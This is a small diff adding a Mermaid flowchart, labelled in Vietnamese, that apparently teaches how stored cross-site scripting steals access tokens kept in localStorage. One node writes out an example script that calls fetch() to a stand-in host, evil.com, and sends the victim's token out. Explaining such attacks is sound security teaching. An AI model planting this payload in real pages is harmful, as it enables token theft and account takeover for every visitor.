@@ -1,0 +1,7 @@
+flowchart TB
+  a["Kẻ tấn công chèn script vào trang (vd: qua ô bình luận không được lọc)"]
+  a --> b["#lt;script#gt;<br/>fetch(#quot;https://evil.com/steal?t=#quot; + localStorage.getItem(#quot;access_token#quot;))<br/>#lt;/script#gt;"]
+  b --> c["MỌI user xem trang đó đều bị gửi token cho kẻ tấn công 💀"]
+  classDef bad fill:#fdecea,stroke:#d9534f,color:#222
+  class c bad
+  style b font-family:monospace
